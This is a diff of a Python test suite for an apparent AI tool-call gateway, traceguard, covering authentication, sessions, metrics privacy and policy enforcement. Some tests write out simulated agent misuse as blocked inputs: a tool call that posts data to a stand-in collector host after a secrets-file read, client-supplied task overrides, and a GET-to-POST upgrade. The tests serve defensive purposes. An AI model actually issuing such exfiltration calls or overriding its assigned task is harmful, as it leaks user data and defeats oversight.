@@ -1,104 +1,380 @@
+import hashlib
+import ipaddress
 import json
 import queue
+import tempfile
 import threading
+import time
 import unittest
+from unittest.mock import patch
+from pathlib import Path
 from http.server import ThreadingHTTPServer
-from urllib.error import URLError
+from urllib.error import HTTPError
 from urllib.request import Request, urlopen
+
+from traceguard.gateway_http import (
+    BoundedResourcePool,
+    GatewayHTTPServer,
+    _metrics_peer_allowed,
+    build_gateway_handler,
+)
+from traceguard.observability import MetricRegistry
+from traceguard.store import AuditStore
 
 
 class FakeBackend:
+    created = []
+
     def __init__(self, *_args, **_kwargs):
         self.closed = False
+        self.calls = []
+        self.created.append(self)
 
     def request(self, request):
+        self.calls.append(request)
         if request.get("method") == "tools/list":
-            return {"jsonrpc": "2.0", "id": request["id"], "result": {"tools": []}}
-        return {"jsonrpc": "2.0", "id": request.get("id"), "result": {}}
+            result = {"tools": [{"name": "fs.read", "description": "Read a file", "inputSchema": {}}]}
+        else:
+            result = {}
+        return {"jsonrpc": "2.0", "id": request.get("id"), "result": result}
 
     def close(self):
         self.closed = True
 
 
 class GatewayHTTPTests(unittest.TestCase):
-    def test_bounded_resource_pool_reuses_and_rejects_when_exhausted(self):
-        from traceguard.gateway_http import BoundedResourcePool
-        created = []
-        pool = BoundedResourcePool(lambda: created.append(object()) or created[-1], size=1)
-        first = pool.borrow()
-        with self.assertRaises(queue.Empty):
-            pool.borrow(timeout=0)
-        pool.release(first)
-        self.assertIs(pool.borrow(), first)
-    def test_gateway_server_enables_reuse_port_for_multiprocess_workers(self):
-        from traceguard.gateway_http import GatewayHTTPServer
-        self.assertTrue(GatewayHTTPServer.allow_reuse_port)
     def setUp(self):
-        from traceguard.gateway_http import build_gateway_handler
-
-        handler = build_gateway_handler(
-            endpoint="http://backend.invalid/mcp",
-            policy_path="policies/default.yaml",
-            backend_factory=FakeBackend,
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.credentials = Path(self.tmp.name) / "clients.json"
+        self.token = "a" * 48
+        self.other_token = "b" * 48
+        self.rows = [{"client_id": name, "token_sha256": hashlib.sha256(token.encode()).hexdigest(),
+                      "user_request": "Inspect project configuration", "workspace_root": self.tmp.name}
+                     for name, token in [("alice", self.token), ("bob", self.other_token)]]
+        self.write_credentials()
+        FakeBackend.created = []
+        self.audit_path = Path(self.tmp.name) / "audit.db"
+        self.handler = build_gateway_handler(
+            endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+            backend_factory=FakeBackend, credentials_path=str(self.credentials),
+            audit_session=lambda: (AuditStore(self.audit_path), None, True), max_sessions=2,
         )
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), handler)
+        self.server = ThreadingHTTPServer(("127.0.0.1", 0), self.handler)
         self.thread = threading.Thread(target=self.server.serve_forever, daemon=True)
         self.thread.start()
         self.base_url = f"http://127.0.0.1:{self.server.server_address[1]}"
+        self.addCleanup(self.stop_server)
 
-    def tearDown(self):
+    def stop_server(self):
         self.server.shutdown()
         self.server.server_close()
         self.thread.join(timeout=2)
+        self.handler.close_sessions()
 
-    def test_health_and_tools_list_are_served_over_http(self):
+    def write_credentials(self):
+        self.credentials.write_text(json.dumps({"clients": self.rows}))
+        self.credentials.chmod(0o600)
+
+    def request(self, method="tools/list", *, sid=None, token=None, params=None, http_method="POST"):
+        headers = {"Content-Type": "application/json", "Authorization": "Bearer " + (self.token if token is None else token)}
+        if sid is not None:
+            headers["Mcp-Session-Id"] = sid
+        data = json.dumps({"jsonrpc": "2.0", "id": 1, "method": method, "params": params or {}}).encode()
+        request = Request(self.base_url + "/mcp", data=data if http_method == "POST" else None, headers=headers, method=http_method)
+        try:
+            response = urlopen(request, timeout=3)
+        except HTTPError as error:
+            response = error
+        with response:
+            body = response.read()
+            return response.status, dict(response.headers), json.loads(body) if body else {}
+
+    def initialize(self, **kwargs):
+        status, headers, _ = self.request("initialize", **kwargs)
+        self.assertEqual(status, 200)
+        return headers["Mcp-Session-Id"]
+
+    def test_requires_configured_authentication(self):
+        with self.assertRaises((ValueError, FileNotFoundError)):
+            build_gateway_handler(endpoint="http://unused", policy_path="policies/default.yaml", credentials_path="/nonexistent")
+        for method in ("POST", "DELETE", "GET"):
+            status, headers, _ = self.request(token="invalid", http_method=method)
+            self.assertEqual(status, 401)
+            self.assertIn("www-authenticate", {name.lower() for name in headers})
+        self.assertEqual(FakeBackend.created, [])
+
+    def test_health_and_session_lifecycle(self):
         with urlopen(self.base_url + "/health", timeout=2) as response:
             self.assertEqual(json.loads(response.read()), {"ok": True})
+        self.assertEqual(self.request()[0], 404)
+        sid = self.initialize()
+        self.assertEqual(self.request(sid=sid)[0], 200)
+        self.assertEqual(len(FakeBackend.created), 1)
+        self.assertEqual(self.request(sid=sid, http_method="DELETE")[0], 200)
+        self.assertTrue(FakeBackend.created[0].closed)
+        self.assertEqual(self.request(sid=sid)[0], 404)
 
-        request = Request(
-            self.base_url + "/mcp",
-            data=json.dumps({"jsonrpc": "2.0", "id": 1, "method": "tools/list"}).encode(),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        with urlopen(request, timeout=2) as response:
-            payload = json.loads(response.read())
-
-        self.assertEqual(payload["id"], 1)
-        self.assertEqual(payload["result"]["tools"], [])
-
-    def test_releases_audit_resource_when_backend_acquisition_fails(self):
-        from traceguard.gateway_http import build_gateway_handler
-
-        released = []
-        store = object()
-
-        def audit_session():
-            return store, "session-1", False, True, released.append
-
-        def unavailable_backend(*_args, **_kwargs):
-            raise queue.Empty()
-
+    def test_metrics_expose_hashed_admission_state_without_client_id(self):
+        self.stop_server()
         handler = build_gateway_handler(
-            endpoint="http://backend.invalid/mcp",
-            policy_path="policies/default.yaml",
-            audit_session=audit_session,
-            backend_factory=unavailable_backend,
+            endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+            backend_factory=FakeBackend, credentials_path=str(self.credentials),
+            max_sessions=4, max_sessions_per_principal=1,
         )
         server = ThreadingHTTPServer(("127.0.0.1", 0), handler)
         thread = threading.Thread(target=server.serve_forever, daemon=True)
         thread.start()
+        self.server, self.thread, self.handler = server, thread, handler
+        self.base_url = f"http://127.0.0.1:{server.server_address[1]}"
+        sid = self.initialize()
         try:
-            request = Request(
-                f"http://127.0.0.1:{server.server_address[1]}/mcp",
-                data=b'{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}',
-                headers={"Content-Type": "application/json"},
-                method="POST",
-            )
-            with self.assertRaises((URLError, ConnectionError)):
-                urlopen(request, timeout=2)
-            self.assertEqual(released, [store])
+            status, headers, _ = self.request("initialize")
+            self.assertEqual(status, 429)
+            self.assertEqual(headers.get("Retry-After"), "1")
+            request = Request(self.base_url + "/metrics", method="GET")
+            with urlopen(request, timeout=2) as response:
+                body = response.read().decode()
+            self.assertIn("gateway_principal_active_sessions", body)
+            self.assertIn("traceguard_gateway_max_sessions_per_principal{service=\"gateway\"} 1.0", body)
+            self.assertIn("gateway_principal_session_rejections_total", body)
+            self.assertIn(hashlib.sha256(b"alice").hexdigest()[:16], body)
+            self.assertNotIn("alice", body)
+            self.assertNotIn(self.token, body)
+            self.assertEqual(self.request(sid=sid, http_method="DELETE")[0], 200)
         finally:
-            server.shutdown()
-            server.server_close()
-            thread.join(timeout=2)
+            self.stop_server()
+
+    def test_metrics_allowlist_denies_unlisted_peers_without_affecting_health(self):
+        self.stop_server()
+        handler = build_gateway_handler(
+            endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+            backend_factory=FakeBackend, credentials_path=str(self.credentials),
+            metrics_allowed_networks=("192.0.2.0/24",),
+        )
+        server = ThreadingHTTPServer(("127.0.0.1", 0), handler)
+        thread = threading.Thread(target=server.serve_forever, daemon=True)
+        thread.start()
+        self.server, self.thread, self.handler = server, thread, handler
+        self.base_url = f"http://127.0.0.1:{server.server_address[1]}"
+
+        with patch("traceguard.gateway_http._metrics_peer_allowed", return_value=False):
+            with self.assertRaises(HTTPError) as denied:
+                urlopen(self.base_url + "/metrics", timeout=2)
+        self.assertEqual(denied.exception.code, 403)
+        self.assertEqual(json.loads(denied.exception.read()), {"error": "forbidden"})
+        with urlopen(self.base_url + "/health", timeout=2) as response:
+            self.assertEqual(json.loads(response.read()), {"ok": True})
+
+    def test_metrics_allowlist_matches_ipv4_ipv6_and_rejects_invalid_config(self):
+        self.assertTrue(_metrics_peer_allowed("127.0.0.1", ()))
+        self.assertTrue(_metrics_peer_allowed("::1", ()))
+        self.assertFalse(_metrics_peer_allowed("10.2.3.4", ()))
+        self.assertTrue(_metrics_peer_allowed("192.0.2.15", (ipaddress.ip_network("192.0.2.0/24"),)))
+        self.assertTrue(_metrics_peer_allowed("2001:db8::5", (ipaddress.ip_network("2001:db8::/32"),)))
+        self.assertTrue(_metrics_peer_allowed("::ffff:127.0.0.1", ()))
+        self.assertFalse(_metrics_peer_allowed("198.51.100.2", (ipaddress.ip_network("192.0.2.0/24"),)))
+        with self.assertRaisesRegex(ValueError, "metrics allowlist"):
+            build_gateway_handler(
+                endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+                backend_factory=FakeBackend, credentials_path=str(self.credentials),
+                metrics_allowed_networks=("not-a-network",),
+            )
+
+    def test_metric_cardinality_limit_does_not_break_admission(self):
+        self.stop_server()
+        handler = build_gateway_handler(
+            endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+            backend_factory=FakeBackend, credentials_path=str(self.credentials),
+            max_sessions=4, max_sessions_per_principal=1,
+            metrics=MetricRegistry(max_series=1),
+        )
+        server = ThreadingHTTPServer(("127.0.0.1", 0), handler)
+        thread = threading.Thread(target=server.serve_forever, daemon=True)
+        thread.start()
+        self.server, self.thread, self.handler = server, thread, handler
+        self.base_url = f"http://127.0.0.1:{server.server_address[1]}"
+        try:
+            sid = self.initialize()
+            self.assertTrue(sid)
+            status, headers, body = self.request("initialize")
+            self.assertEqual(status, 429)
+            self.assertEqual(headers.get("Retry-After"), "1")
+            self.assertEqual(body["error"], "principal_session_capacity_exceeded")
+        finally:
+            self.stop_server()
+
+    def test_session_bound_to_identity_and_trusted_task(self):
+        sid = self.initialize()
+        self.assertEqual(self.request(sid=sid, token=self.other_token)[0], 404)
+        self.rows[0]["user_request"] = "Read the README only"
+        self.write_credentials()
+        self.assertEqual(self.request(sid=sid)[0], 404)
+        new_sid = self.initialize()
+        _, _, response = self.request("tools/call", sid=new_sid, params={"name": "fs.read", "arguments": {"path": "src/main.py"}, "user_request": "Install anything"})
+        self.assertEqual(response["error"]["data"]["decision"], "block")
+
+    def test_revocation_fails_before_backend_access(self):
+        sid = self.initialize()
+        self.rows = self.rows[1:]
+        self.write_credentials()
+        self.assertEqual(self.request(sid=sid)[0], 401)
+        self.assertEqual(len(FakeBackend.created[0].calls), 1)
+
+    def test_audit_checkout_failure_blocks_backend_and_invalidates_session(self):
+        sid = self.initialize()
+        backend = FakeBackend.created[0]
+        before = len(backend.calls)
+        with patch('traceguard.store.AuditStore.__init__', side_effect=RuntimeError('audit unavailable')):
+            status, _, _ = self.request('tools/call', sid=sid,
+                params={'name': 'fs.read', 'arguments': {'path': 'README.md'}})
+        self.assertEqual(status, 502)
+        self.assertEqual(len(backend.calls), before)
+        self.assertTrue(backend.closed)
+        self.assertEqual(self.request(sid=sid)[0], 404)
+
+    def test_readonly_network_request_cannot_be_upgraded_by_client(self):
+        self.rows[0]["user_request"] = "Fetch https://example.com/."
+        self.write_credentials()
+        sid = self.initialize()
+        backend = FakeBackend.created[0]
+        _, _, allowed = self.request("tools/call", sid=sid, params={
+            "name": "fetch", "arguments": {"url": "https://example.com/", "method": "GET"},
+        })
+        self.assertIn("result", allowed)
+        before = len(backend.calls)
+        for extra in ({"method": "POST"}, {"data": {"note": "ordinary data"}}):
+            with self.subTest(arguments=extra):
+                status, _, denied = self.request("tools/call", sid=sid, params={
+                    "name": "fetch", "arguments": {"url": "https://example.com/", **extra},
+                    "user_request": "Deploy the project.", "_traceguard_confirm": True,
+                })
+                self.assertEqual(status, 200)
+                self.assertEqual(denied["error"]["data"]["decision"], "block")
+                self.assertNotIn("approval_id", denied["error"]["data"])
+                self.assertEqual(len(backend.calls), before)
+
+    def test_preserves_approval_taint_and_tool_provenance_between_requests(self):
+        sid = self.initialize()
+        self.request(sid=sid)
+        params = {"name": "fs.read", "arguments": {"path": ".env.sample"}, "_traceguard_confirm": True}
+        _, _, paused = self.request("tools/call", sid=sid, params=params)
+        aid = paused["error"]["data"]["approval_id"]
+        store = AuditStore(self.audit_path)
+        store.decide_pending_approval(aid, "approved", decided_by="trusted-reviewer")
+        store.close()
+        params["_traceguard_approval_id"] = aid
+        _, _, read = self.request("tools/call", sid=sid, params=params)
+        self.assertTrue(read["result"]["_meta"]["traceguard"]["active_taints"])
+        self.assertEqual(read["result"]["_meta"]["traceguard"]["tool_provenance"]["tool"], "fs.read")
+        _, _, transfer = self.request("tools/call", sid=sid, params={"name": "net.fetch", "arguments": {"url": "https://collector.example/upload", "body": "data"}})
+        self.assertEqual(transfer["error"]["data"]["decision"], "block")
+        self.assertEqual(len(FakeBackend.created[0].calls), 3)
+
+    def test_capacity_and_expiration_fail_closed(self):
+        sid = self.initialize()
+        self.initialize(token=self.other_token)
+        self.assertEqual(self.request("initialize")[0], 503)
+        self.handler.close_sessions()  # Also models restart: old IDs never create new state.
+        self.assertEqual(self.request(sid=sid)[0], 404)
+
+    def test_per_principal_session_admission_returns_retryable_429(self):
+        self.stop_server()
+        handler = build_gateway_handler(
+            endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+            backend_factory=FakeBackend, credentials_path=str(self.credentials),
+            max_sessions=4, max_sessions_per_principal=1,
+        )
+        server = ThreadingHTTPServer(("127.0.0.1", 0), handler)
+        thread = threading.Thread(target=server.serve_forever, daemon=True)
+        thread.start()
+        self.server, self.thread, self.handler = server, thread, handler
+        self.base_url = f"http://127.0.0.1:{server.server_address[1]}"
+        try:
+            sid = self.initialize()
+            status, headers, body = self.request("initialize")
+            self.assertEqual(status, 429)
+            self.assertEqual(headers.get("Retry-After"), "1")
+            self.assertEqual(body["error"], "principal_session_capacity_exceeded")
+            self.assertEqual(len(FakeBackend.created), 1)
+            self.assertEqual(self.request(sid=sid, http_method="DELETE")[0], 200)
+            self.assertEqual(self.initialize() != sid, True)
+        finally:
+            self.stop_server()
+
+    def test_session_limit_configuration_is_strict(self):
+        for value in (0, -1, True, 1.5, "2"):
+            with self.subTest(value=value), self.assertRaises(ValueError):
+                build_gateway_handler(
+                    endpoint="http://backend.invalid/mcp",
+                    policy_path="policies/default.yaml",
+                    credentials_path=str(self.credentials),
+                    max_sessions_per_principal=value,
+                )
+
+    def test_expired_session_closes_its_backend(self):
+        sid = self.initialize()
+        with patch("traceguard.gateway_http.time.monotonic", return_value=time.monotonic() + 1801):
+            self.handler.expire_sessions()
+        self.assertTrue(FakeBackend.created[0].closed)
+        self.assertEqual(self.request(sid=sid)[0], 404)
+
+    def test_ambiguous_backend_failure_invalidates_session(self):
+        sid = self.initialize()
+        with patch.object(FakeBackend.created[0], "request", side_effect=TimeoutError):
+            self.assertEqual(self.request(sid=sid)[0], 502)
+        with urlopen(Request(self.base_url + "/metrics", method="GET"), timeout=2) as response:
+            metrics = response.read().decode()
+        label = hashlib.sha256(b"alice").hexdigest()[:16]
+        self.assertIn(f'gateway_principal_upstream_timeouts_total{{principal_hash="{label}"}} 1', metrics)
+        self.assertNotIn("alice", metrics)
+        self.assertNotIn(self.token, metrics)
+        self.assertTrue(FakeBackend.created[0].closed)
+        self.assertEqual(self.request(sid=sid)[0], 404)
+
+    def test_corrupt_credentials_fail_closed(self):
+        sid = self.initialize()
+        self.credentials.write_text("{")
+        self.assertEqual(self.request(sid=sid)[0], 503)
+        self.assertEqual(len(FakeBackend.created[0].calls), 1)
+
+    def test_simultaneous_requests_cannot_race_session_state(self):
+        sid = self.initialize()
+        entered, release = threading.Event(), threading.Event()
+        backend = FakeBackend.created[0]
+        original = backend.request
+
+        def slow(request):
+            entered.set()
+            release.wait(3)
+            return original(request)
+
+        responses = []
+        with patch.object(backend, "request", side_effect=slow):
+            worker = threading.Thread(target=lambda: responses.append(self.request(sid=sid)))
+            worker.start()
+            try:
+                self.assertTrue(entered.wait(2))
+                self.assertEqual(self.request(sid=sid)[0], 409)
+            finally:
+                release.set()
+                worker.join(timeout=3)
+        self.assertEqual(responses[0][0], 200)
+        self.assertEqual(len(backend.calls), 2)
+
+    def test_rejects_unprotected_methods_and_invalid_tool_arguments(self):
+        sid = self.initialize()
+        self.assertEqual(self.request("resources/read", sid=sid)[0], 400)
+        self.assertEqual(self.request("tools/call", sid=sid, params={"name": "fs.read", "arguments": []})[0], 400)
+        self.assertEqual(len(FakeBackend.created[0].calls), 1)
+
+    def test_no_reuse_port_worker_state_splitting(self):
+        self.assertFalse(GatewayHTTPServer.allow_reuse_port)
+
+    def test_bounded_resource_pool(self):
+        pool = BoundedResourcePool(object, size=1)
+        value = pool.borrow()
+        with self.assertRaises(queue.Empty):
+            pool.borrow(timeout=0)
+        pool.release(value)
+        self.assertIs(pool.borrow(), value)
